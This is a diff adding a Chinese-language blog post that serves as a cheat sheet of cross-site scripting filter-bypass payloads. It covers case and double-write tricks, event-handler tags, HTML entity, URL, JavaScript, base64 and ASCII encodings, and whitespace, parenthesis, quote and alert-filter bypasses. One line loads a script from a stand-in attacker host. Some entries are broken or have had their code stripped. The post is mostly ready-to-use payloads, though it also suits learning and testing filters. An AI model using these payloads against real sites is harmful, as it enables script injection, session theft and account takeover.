@@ -1,0 +1,137 @@
+{
+  "title": "XSS攻击绕过方法",
+  "date": "2025-01-16T18:42:35+08:00",
+  "lastmod": "2025-05-07T23:46:25+08:00",
+  "draft": false,
+  "url": "/2025/01/16/xss攻击绕过方法/",
+  "wordpress_id": 114,
+  "wordpress_source": "https://sun1028.top/2025/01/16/xss%e6%94%bb%e5%87%bb%e7%bb%95%e8%bf%87%e6%96%b9%e6%b3%95/",
+  "description": "简单的绕过方式 1.大小写绕过 针对后端匹配敏感字符是未考虑大小写语义相同的情况，比如<script&g […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h2 class="wp-block-heading">简单的绕过方式</h2>
+<h3 class="wp-block-heading">1.大小写绕过</h3>
+<p class="wp-block-paragraph">针对后端匹配敏感字符是未考虑大小写语义相同的情况，比如&lt;script&gt;和&lt;ScRiPT&gt;这俩对于前端来说都一样，所以可以达到绕过的目的</p>
+<pre class="wp-block-preformatted">&lt;ScRipT&gt;alert('1')&lt;ScriPt&gt;</pre>
+<h3 class="wp-block-heading">2.双写绕过</h3>
+<p class="wp-block-paragraph">针对后端对敏感字符进行了替换的情况，如将script替换可以以scrscriptipt来进行绕过</p>
+<p class="wp-block-paragraph">onclick–&gt;ononclick</p>
+<pre class="wp-block-preformatted">&lt;scrscriptipt&gt;alert("1")&lt;scrscriptipt&gt;</pre>
+<h3 class="wp-block-heading">3.常见绕过方式</h3>
+<ol class="wp-block-list">
+<li>使用不完整的HTML标签 • 代码：&lt;scr&lt;script&gt;ipt&gt;alert(‘XSS’)&lt;/script&gt; • 解释：通过创建不完整的标签来混淆过滤器。 • 应用：适用于过滤器尝试纠正不完整的标签时。</li>
+<li>使用不寻常的标签 • 代码：&lt;xss&gt;&lt;script&gt;alert(‘XSS’)&lt;/script&gt; • 解释：利用浏览器容错机制来解析异常标签。 • 应用：适用于简单的标签名过滤。</li>
+<li>利用CDATA • 代码：&lt;![CDATA[&lt;script&gt;]]&gt;alert(‘XSS’)&lt;!– • 解释：利用CDATA区块绕过。 • 应用：在XML或XHTML上下文中使用。</li>
+<li>利用注释 • 代码：&lt;!–&lt;script&gt;alert(‘XSS’)&lt;/script&gt;–&gt; • 解释：在脚本中添加HTML注释来混淆过滤器。 • 应用：在处理HTML注释时的过滤器绕过。</li>
+<li>使用文档对象模型（DOM） • 代码：<a>Click me</a> • 解释：通过DOM方法来执行脚本。 • 应用：适用于过滤器不处理javascript伪协议的情况。</li>
+<li>利用事件元素• 代码：&lt;audio src=”x” onerror=”alert(‘XSS’)”/&gt; • 解释：利用HTML5元素的事件。 • 应用：在支持HTML5的网站中绕过过滤。</li>
+<li>使用特殊字符 • 代码：&lt;scr\0ipt&gt;alert(‘XSS’)&lt;/scr\0ipt&gt; • 解释：在关键词中插入特殊字符（如空字符）来绕过过滤。 • 应用：当过滤器不处理特 殊字符时。</li>
+<li>利用外部脚本 • 代码：&lt;script src=”http://attacker.com/xss.js”&gt;&lt;/script&gt; • 解释：通过外部文件引入脚本。 • 应用：适用于过滤器未限制外部资源的情况。</li>
+<li>利用CSS注入 • 代码：&lt;div style=”background:url(javascript:alert(‘XSS’))”&gt;&lt;/div&gt; • 解释：通过CSS属性执行脚本。 • 应用：适用于过滤器不充分处理样式属性的情况。</li>
+<li>利用JavaScript事件 • 代码： • 解释：通过HTML元素的事件处理器注入脚本。 • 应用：在标签属性中注入脚本，而不是直接使用&lt;script&gt;标签。</li>
+</ol>
+<h2 class="wp-block-heading">编码绕过</h2>
+<p class="wp-block-paragraph">浏览器对 XSS 代码的解析顺序为：<strong>HTML解码 —— URL解码 —— JS解码(只支持UNICODE)</strong>。</p>
+<h3 class="wp-block-heading">1. html 实体编码</h3>
+<p class="wp-block-paragraph"><strong>当可控点为单个标签属性时，可以使用 html 实体编码。</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="可控点"&gt;test&lt;/a&gt;<br/>​<br/>&lt;iframe src="可控点"&gt;test&lt;iframe&gt;<br/>&lt;img src=x onerror="可控点"&gt;</pre>
+<p class="wp-block-paragraph"><strong>Payload</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="javascript:alert(1)"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>十进制</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="&amp;#106;&amp;#97;&amp;#118;&amp;#97;&amp;#115;&amp;#99;&amp;#114;&amp;#105;&amp;#112;&amp;#116;&amp;#58;&amp;#97;&amp;#108;&amp;#101;&amp;#114;&amp;#116;&amp;#40;&amp;#49;&amp;#41;"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>十六进制</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="&amp;#x6a;&amp;#x61;&amp;#x76;&amp;#x61;&amp;#x73;&amp;#x63;&amp;#x72;&amp;#x69;&amp;#x70;&amp;#x74;&amp;#x3a;&amp;#x61;&amp;#x6c;&amp;#x65;&amp;#x72;&amp;#x74;&amp;#x28;&amp;#x31;&amp;#x29;"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>可以不带分号</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="&amp;#x6a&amp;#x61&amp;#x76&amp;#x61&amp;#x73&amp;#x63&amp;#x72&amp;#x69&amp;#x70&amp;#x74&amp;#x3a&amp;#x61&amp;#x6c&amp;#x65&amp;#x72&amp;#x74&amp;#x28&amp;#x31&amp;#x29"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>可以填充0</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="&amp;#x006a&amp;#x0061&amp;#x0076&amp;#x0061&amp;#x0073&amp;#x0063&amp;#x0072&amp;#x0069&amp;#x0070&amp;#x0074&amp;#x003a&amp;#x0061&amp;#x006c&amp;#x0065&amp;#x0072&amp;#x0074&amp;#x0028&amp;#x0031&amp;#x0029"&gt;test&lt;/a&gt;</pre>
+<h3 class="wp-block-heading">2. url 编码</h3>
+<p class="wp-block-paragraph"><strong>当注入点存在 href 或者 src 属性时，可以使用 url 编码。</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="可控点"&gt;test&lt;/a&gt;<br/>​<br/>&lt;iframe src="可控点"&gt;test&lt;/iframe&gt;</pre>
+<p class="wp-block-paragraph"><strong>Payload</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="javascript:alert(1)"&gt;test&lt;/a&gt;<br/>​<br/>&lt;iframe src="javascript:alert(1)"&gt;test&lt;/iframe&gt;</pre>
+<p class="wp-block-paragraph"><strong>注：url 解析过程中，不能对协议类型进行任何的编码操作，所以 javascript: 协议头需要保留。</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="javascript:%61%6c%65%72%74%28%31%29"&gt;test&lt;/a&gt;<br/>​<br/>&lt;iframe src="javascript:%61%6c%65%72%74%28%31%29"&gt;test&lt;/iframe&gt;</pre>
+<p class="wp-block-paragraph"><strong>可以二次编码</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="javascript:%2561%256c%2565%2572%2574%2528%2531%2529"&gt;test&lt;/a&gt;<br/>​<br/>&lt;iframe src="javascript:%2561%256c%2565%2572%2574%2528%2531%2529"&gt;test&lt;/iframe&gt;</pre>
+<h3 class="wp-block-heading">3. js 编码</h3>
+<p class="wp-block-paragraph"><strong>解析的时候字符或者字符串仅会被解码为字符串文本或者标识符名称，例如 js 解析器工作的时候将<code>\u0061\u006c\u0065\u0072\u0074</code>进行解码后为<code>alert</code>，而<code>alert</code>是一个有效的标识符名称，它是能被正常解析的。但是像圆括号、双引号、单引号等等这些字符就只能被当作普通的文本，从而导致无法执行。</strong></p>
+<p class="wp-block-paragraph"><strong>由于 js 是最后进行解析的，所以如果混合编码，需要先使用 js 编码再进行 url 编码或者 html 实体编码。</strong></p>
+<p class="wp-block-paragraph"><strong>js 编码策略：</strong></p>
+<ol class="wp-block-list">
+<li>“” 加上三个八进制数字，如果个数不够，前面补0，例如 “&lt;” 编码为 “\074”</li>
+<li>“\x” 加上两个十六进制数字，如果个数不够，前面补0，例如 “&lt;” 编码为 “\x3c”</li>
+<li>“\u” 加上四个十六进制数字，如果个数不够，前面补0，例如 “&lt;” 编码为 “\u003c”</li>
+<li>对于一些控制字符，使用特殊的 C 类型的转义风格（例如 \n 和 \r）</li>
+</ol>
+<pre class="wp-block-preformatted">&lt;img src=x onerror="可控点"&gt;<br/>​<br/>&lt;input onfocus=location="可控点" autofocus&gt; </pre>
+<p class="wp-block-paragraph"><strong>Payload</strong></p>
+<pre class="wp-block-preformatted">&lt;img src=x onerror="alert(1)"&gt;<br/>​<br/>&lt;input onfocus=location="alert(1)" autofocus&gt; </pre>
+<p class="wp-block-paragraph"><strong>Unicode 编码</strong></p>
+<pre class="wp-block-preformatted">&lt;img src=x onerror="\u0061\u006c\u0065\u0072\u0074(1)"&gt;<br/>​<br/>&lt;input onfocus=location="javascript:\u0061\u006C\u0065\u0072\u0074\u0028\u0031\u0029" autofocus&gt; </pre>
+<p class="wp-block-paragraph"><strong>注：</strong></p>
+<p class="wp-block-paragraph"><strong>Unicode 编码时，只能对有效的标识符进行编码，否则非标识符解码后不能解析执行。例如 javascript:alert(1) ，进行 Unicode 编码时，只能对 alert 和 “1” 进行编码，框号编码后会被当成文本字符，不能执行。*</strong>*ascii 八进制和十六进制编码使用时需要 eval、setTimeout等函数传递变量，并且可以对整个传递参数进行编码。例如 eval(“alert(1)”)，可以对 “alert(1)” 整个进行八进制、十六进制或者 Unicode 编码(双引号不参与)。**</p>
+<p class="wp-block-paragraph"><strong>八进制和十六进制</strong></p>
+<p class="wp-block-paragraph">setTimeout() 是属于 window 的方法，该方法用于在指定的毫秒数后调用函数或计算表达式。</p>
+<p class="wp-block-paragraph">语法：<code>setTimeout(要执行的代码, 等待的毫秒数)</code></p>
+<pre class="wp-block-preformatted">setTimeout(JavaScript 函数, 等待的毫秒数)<br/>1.&lt;svg/onload=setTimeout('\x61\x6C\x65\x72\x74\x28\x31\x29')&gt;<br/>2.&lt;svg/onload=setTimeout('\141\154\145\162\164\050\061\051')&gt;<br/>3.&lt;svg/onload=setTimeout('\u0061\u006C\u0065\u0072\u0074\u0028\u0031\u0029')&gt;<br/>4.&lt;script&gt;eval("\x61\x6C\x65\x72\x74\x28\x31\x29")&lt;/script&gt;<br/>5.&lt;script&gt;eval("\141\154\145\162\164\050\061\051")&lt;/script&gt;<br/>6.&lt;script&gt;eval("\u0061\u006C\u0065\u0072\u0074\u0028\u0031\u0029")&lt;/script&gt;</pre>
+<h3 class="wp-block-heading">4. 混合编码</h3>
+<pre class="wp-block-preformatted">&lt;a href="可控点"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>Payload</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="javascript:alert(1)"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>html 编码</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="&amp;#x6a;&amp;#x61;&amp;#x76;&amp;#x61;&amp;#x73;&amp;#x63;&amp;#x72;&amp;#x69;&amp;#x70;&amp;#x74;&amp;#x3a;&amp;#x61;&amp;#x6c;&amp;#x65;&amp;#x72;&amp;#x74;&amp;#x28;&amp;#x31;&amp;#x29;"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>Unicode 编码</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="javascript:\u0061\u006c\u0065\u0072\u0074(1)"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>注：Unicode 编码不能对括号使用</strong></p>
+<p class="wp-block-paragraph"><strong>url 编码</strong></p>
+<pre class="wp-block-preformatted">&lt;a href="javascript:%61%6c%65%72%74%28%31%29"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>由于浏览器对 xss 代码的解析过程是：html解析 —— url解析 —— js解析，所以可以编码方式进行组合绕过。</strong></p>
+<pre class="wp-block-preformatted">1. 原代码<br/>&lt;a href="javascript:alert(1)"&gt;test&lt;/a&gt;<br/>2. 对alert进行JS编码（unicode编码）<br/>&lt;a href="javascript:\u0061\u006c\u0065\u0072\u0074(1)"&gt;test&lt;/a&gt;<br/>3. 对href标签中的\u0061\u006c\u0065\u0072\u0074进行URL编码<br/>&lt;a href="javascript:%5c%75%30%30%36%31%5c%75%30%30%36%63%5c%75%30%30%36%35%5c%75%30%30%37%32%5c%75%30%30%37%34(1)"&gt;test&lt;/a&gt;<br/>4. 对href标签中的javascript:%5c%75%30%30%36%31%5c%75%30%30%36%63%5c%75%30%30%36%35%5c%75%30%30%37%32%5c%75%30%30%37%34(1)进行HTML编码：<br/>&lt;a href="&amp;#x6a;&amp;#x61;&amp;#x76;&amp;#x61;&amp;#x73;&amp;#x63;&amp;#x72;&amp;#x69;&amp;#x70;&amp;#x74;&amp;#x3a;&amp;#x25;&amp;#x35;&amp;#x63;&amp;#x25;&amp;#x37;&amp;#x35;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x36;&amp;#x25;&amp;#x33;&amp;#x31;&amp;#x25;&amp;#x35;&amp;#x63;&amp;#x25;&amp;#x37;&amp;#x35;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x36;&amp;#x25;&amp;#x36;&amp;#x33;&amp;#x25;&amp;#x35;&amp;#x63;&amp;#x25;&amp;#x37;&amp;#x35;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x36;&amp;#x25;&amp;#x33;&amp;#x35;&amp;#x25;&amp;#x35;&amp;#x63;&amp;#x25;&amp;#x37;&amp;#x35;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x37;&amp;#x25;&amp;#x33;&amp;#x32;&amp;#x25;&amp;#x35;&amp;#x63;&amp;#x25;&amp;#x37;&amp;#x35;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x30;&amp;#x25;&amp;#x33;&amp;#x37;&amp;#x25;&amp;#x33;&amp;#x34;&amp;#x28;&amp;#x31;&amp;#x29;"&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>注：href、src等加载url的属性可以使用三种混合编码，on事件可以使用html实体编码和js编码混合，但url编码在on事件中不会解析。</strong></p>
+<h3 class="wp-block-heading">5. base64 编码</h3>
+<p class="wp-block-paragraph"><strong>base64 编码通常需要使用到 data 伪协议。</strong></p>
+<p class="wp-block-paragraph"><strong>data 协议使用方法：<code>data:资源类型;编码,内容</code></strong></p>
+<p class="wp-block-paragraph">base64编码内容为</p>
+<pre class="wp-block-preformatted">&lt;script&gt;alert(/xss/)&lt;/script&gt;<br/>PHNjcmlwdD5hbGVydCgveHNzLyk8L3NjcmlwdD4=</pre>
+<p class="wp-block-paragraph">通常与 base64 编码配合 data 协议的标签有 <strong>&lt;object&gt;、&lt;a&gt;、&lt;iframe&gt;</strong></p>
+<pre class="wp-block-preformatted">1.&lt;object&gt; 标签<br/>&lt;object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgveHNzLyk8L3NjcmlwdD4="&gt;&lt;/object&gt;<br/>2.&lt;a&gt; 标签<br/>&lt;a href="data:text/html;base64, PHNjcmlwdD5hbGVydCgveHNzLyk8L3NjcmlwdD4="&gt;test&lt;/a&gt;   （新版浏览器不支持）<br/>3.&lt;iframe&gt; 标签<br/>&lt;iframe src="data:text/html;base64, PHNjcmlwdD5hbGVydCgveHNzLyk8L3NjcmlwdD4="&gt;&lt;/iframe&gt;<br/>4.&lt;embed&gt; 标签<br/>&lt;embed src="data:text/html;base64, PHNjcmlwdD5hbGVydCgveHNzLyk8L3NjcmlwdD4="&gt;&lt;/embed&gt;</pre>
+<p class="wp-block-paragraph"><strong>atob 函数</strong></p>
+<p class="wp-block-paragraph">atob() 方法用于解码使用 base-64 编码的字符串。</p>
+<p class="wp-block-paragraph">语法：<code>window.atob(encodedStr)</code>(encodedStr: 必需，是一个通过 btoa() 方法编码的字符串)</p>
+<pre class="wp-block-preformatted">1.&lt;a href=javascript:eval(atob('YWxlcnQoMSk='))&gt;test&lt;/a&gt;<br/>2.&lt;a href=javascript:eval(window.atob('YWxlcnQoMSk='))&gt;test&lt;/a&gt;<br/>3.&lt;a href=javascript:eval(window['atob']('YWxlcnQoMSk='))&gt;test&lt;/a&gt;<br/>4.&lt;img src=x onmouseover="eval(window.atob('YWxlcnQoMSk='))"&gt;<br/>5.&lt;img src=x onerror="eval(atob('YWxlcnQoMSk='))"&gt;<br/>6.&lt;iframe src="javascript:eval(window['atob']('YWxlcnQoMSk='))"&gt;&lt;/iframe&gt;</pre>
+<h3 class="wp-block-heading">6. ascii 编码</h3>
+<pre class="wp-block-preformatted">alert(1)<br/>十进制：97, 108, 101, 114, 116, 40, 49, 41<br/>十六进制：0x61, 0x6C, 0x65, 0x72, 0x74, 0x28, 0x31, 0x29</pre>
+<p class="wp-block-paragraph"><strong>十进制</strong></p>
+<pre class="wp-block-preformatted">&lt;a href='javascript:eval(String.fromCharCode(97, 108, 101, 114, 116, 40, 49, 41))'&gt;test&lt;/a&gt;</pre>
+<p class="wp-block-paragraph"><strong>十六进制</strong></p>
+<pre class="wp-block-preformatted">&lt;a href='javascript:eval(String.fromCharCode(0x61, 0x6C, 0x65, 0x72, 0x74, 0x28, 0x31, 0x29))'&gt;test&lt;/a&gt;</pre>
+<h2 class="wp-block-heading">空格过滤绕过</h2>
+<p class="wp-block-paragraph">&lt;html&gt;&lt;img<strong>AA</strong>src<strong>AA</strong>onerror<strong>BB</strong>=<strong>BB</strong>alert<strong>CC</strong>(1)<strong>DD</strong>&lt;/html&gt;</p>
+<p class="wp-block-paragraph">A位置可填充 /，/123/，%09，%0A，%0C，%0D，%20 B位置可填充 %09，%0A，%0C，%0D，%20 C位置可填充 %0B，/**/，如果加了双引号，则可以填充 %09，%0A，%0C，%0D，%20 D位置可填充 %09，%0A，%0C，%0D，%20，//，&gt;</p>
+<h2 class="wp-block-heading">圆括号过滤绕过</h2>
+<h3 class="wp-block-heading">1. 反引号替换</h3>
+<pre class="wp-block-preformatted">&lt;script&gt;alert`1`&lt;/script&gt;</pre>
+<h3 class="wp-block-heading">2. throw 绕过</h3>
+<pre class="wp-block-preformatted">&lt;video src onerror="javascript:window.onerror=alert;throw 1"&gt;<br/>&lt;svg/onload="window.onerror=eval;throw'=alert\x281\x29';"&gt;</pre>
+<h2 class="wp-block-heading">单引号过滤绕过</h2>
+<h3 class="wp-block-heading">1. 斜杠替换</h3>
+<pre class="wp-block-preformatted">&lt;script&gt;alert(/xss/)&lt;/script&gt;</pre>
+<h3 class="wp-block-heading">2. 反引号替换</h3>
+<pre class="wp-block-preformatted">&lt;script&gt;alert(`xss`)&lt;/script&gt;</pre>
+<h2 class="wp-block-heading">alert 过滤绕过</h2>
+<h3 class="wp-block-heading">1. prompt 替换</h3>
+<pre class="wp-block-preformatted">&lt;script&gt;prompt(/xss/)&lt;/script&gt;</pre>
+<h3 class="wp-block-heading">2. confirm 替换</h3>
+<pre class="wp-block-preformatted">&lt;script&gt;confirm(/xss/)&lt;/script&gt;</pre>
+<h3 class="wp-block-heading">3. console.log 替换</h3>
+<pre class="wp-block-preformatted">&lt;script&gt;console.log(3)&lt;/script&gt;</pre>
+<h3 class="wp-block-heading">4. document.write 替换</h3>
+<pre class="wp-block-preformatted">&lt;script&gt;document.write(1)&lt;/script&gt;</pre>
+<h3 class="wp-block-heading">5. base64 绕过</h3>
+<pre class="wp-block-preformatted">&lt;img src=x onerror="Function`a${atob`YWxlcnQoMSk=`}```"&gt;<br/>&lt;img src=x onerror="``.constructor.constructor`a${atob`YWxlcnQoMSk=`}```"&gt;</pre>
+
